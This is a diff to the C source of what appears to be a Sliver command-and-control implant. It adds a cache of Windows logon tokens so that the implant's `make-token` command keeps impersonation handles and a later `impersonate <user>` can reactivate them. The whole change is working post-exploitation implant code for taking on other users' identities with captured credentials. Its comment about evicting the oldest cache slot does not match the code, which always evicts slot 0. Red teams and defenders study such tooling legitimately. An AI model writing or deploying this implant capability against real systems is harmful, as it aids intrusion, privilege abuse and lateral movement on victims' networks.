@@ -6,15 +6,137 @@
 #include "sliver/token.h"
 
 #include "sliver/log.h"
+#include "sliver/platform.h"
 
 #include <windows.h>
 
+#include <ctype.h>
 #include <stdio.h>
 #include <stdlib.h>
 #include <string.h>
 
 /* LogonUser + ImpersonateLoggedOnUser, same shape as the Go implant. */
 static unsigned long g_token_error = 0;
+
+/* v0.22 token cache: `make-token` used to impersonate and then close the handle, so a later
+ * `impersonate <user>` had nothing to re-activate. The reference implant keeps the token and
+ * impersonate just switches to it, which is what operators expect after
+ * `make-token` -> `rev2self` -> `impersonate`. Handles live for the process lifetime and are
+ * closed only when the same key is replaced (a session rarely makes more than a handful). */
+#define SLIVER_TOKEN_CACHE 8
+typedef struct {
+  char key[256]; /* lower-case "domain\\user" */
+  HANDLE token;
+} sliver_token_entry_t;
+
+static sliver_token_entry_t g_tokens[SLIVER_TOKEN_CACHE];
+static sliver_mutex_t *g_token_mutex = NULL;
+
+static sliver_mutex_t *token_mutex(void) {
+  if (g_token_mutex == NULL) {
+    /* Benign race: two callers may both create a mutex; one wins, the other is leaked once.
+     * Handlers run on the session thread today - this is belt and braces. */
+    sliver_mutex_t *m = sliver_mutex_create();
+    if (m != NULL) {
+      g_token_mutex = m;
+    }
+  }
+  return g_token_mutex;
+}
+
+static void token_key_from(const char *domain, const char *user, char *out, size_t cap) {
+  size_t i = 0;
+  out[0] = 0;
+  if (user == NULL || user[0] == 0 || cap < 2) {
+    return;
+  }
+  if (domain != NULL && domain[0] != 0) {
+    for (; domain[i] != 0 && i + 1 < cap; ++i) {
+      out[i] = (char)tolower((unsigned char)domain[i]);
+    }
+    if (i + 1 < cap) {
+      out[i++] = '\\';
+    }
+  }
+  for (size_t j = 0; user[j] != 0 && i + 1 < cap; ++j) {
+    out[i++] = (char)tolower((unsigned char)user[j]);
+  }
+  out[i] = 0;
+}
+
+/* Case-insensitive match on the user part: "alice", "CORP\\alice" and "corp\\alice" all find
+ * the entry stored as "corp\\alice". */
+static int token_key_matches(const char *key, const char *want) {
+  const char *k = strrchr(key, '\\');
+  const char *w = strrchr(want, '\\');
+  k = (k != NULL) ? k + 1 : key;
+  w = (w != NULL) ? w + 1 : want;
+  return _stricmp(k, w) == 0;
+}
+
+static void token_cache_store(const char *domain, const char *user, HANDLE token) {
+  sliver_mutex_t *m = token_mutex();
+  char key[256];
+  int slot = -1;
+  int free_slot = -1;
+
+  token_key_from(domain, user, key, sizeof(key));
+  if (key[0] == 0 || m == NULL) {
+    (void)CloseHandle(token);
+    return;
+  }
+  sliver_mutex_lock(m);
+  for (int i = 0; i < SLIVER_TOKEN_CACHE; ++i) {
+    if (g_tokens[i].token == NULL && free_slot < 0) {
+      free_slot = i;
+    }
+    if (g_tokens[i].token != NULL && strcmp(g_tokens[i].key, key) == 0) {
+      slot = i;
+      break;
+    }
+  }
+  if (slot < 0) {
+    slot = free_slot;
+    if (slot < 0) {
+      slot = 0; /* full: evict the oldest slot */
+      (void)CloseHandle(g_tokens[slot].token);
+    }
+    (void)snprintf(g_tokens[slot].key, sizeof(g_tokens[slot].key), "%s", key);
+  } else {
+    (void)CloseHandle(g_tokens[slot].token);
+  }
+  g_tokens[slot].token = token;
+  sliver_mutex_unlock(m);
+}
+
+int sliver_impersonate_cached(const char *username) {
+  sliver_mutex_t *m = token_mutex();
+  HANDLE token = NULL;
+  int found = 0;
+
+  if (username == NULL || username[0] == 0 || m == NULL) {
+    return -1;
+  }
+  sliver_mutex_lock(m);
+  for (int i = 0; i < SLIVER_TOKEN_CACHE; ++i) {
+    if (g_tokens[i].token != NULL && token_key_matches(g_tokens[i].key, username)) {
+      token = g_tokens[i].token;
+      found = 1;
+      break;
+    }
+  }
+  sliver_mutex_unlock(m);
+  if (!found) {
+    LOG_DEBUG("token: impersonate %s: no cached token (make-token first)", username);
+    return -1;
+  }
+  if (!ImpersonateLoggedOnUser(token)) {
+    g_token_error = (unsigned long)GetLastError();
+    LOG_DEBUG("token: ImpersonateLoggedOnUser(%s) failed (%lu)", username, g_token_error);
+    return -1;
+  }
+  return 0;
+}
 
 unsigned long sliver_token_last_error(void) { return g_token_error; }
 
@@ -102,9 +224,12 @@ int sliver_make_token(const char *username, const char *password, const char *do
   ok = ImpersonateLoggedOnUser(token);
   if (!ok) {
     LOG_DEBUG("token: ImpersonateLoggedOnUser failed (%lu)", (unsigned long)GetLastError());
+    (void)CloseHandle(token);
+    return -1;
   }
-  (void)CloseHandle(token);
-  return ok ? 0 : -1;
+  /* Keep the handle so a later `impersonate <user>` can re-activate it (v0.22). */
+  token_cache_store(domain, username, token);
+  return 0;
 }
 
 /* Named-pipe impersonation with a bounded wait: an unbounded ConnectNamedPipe
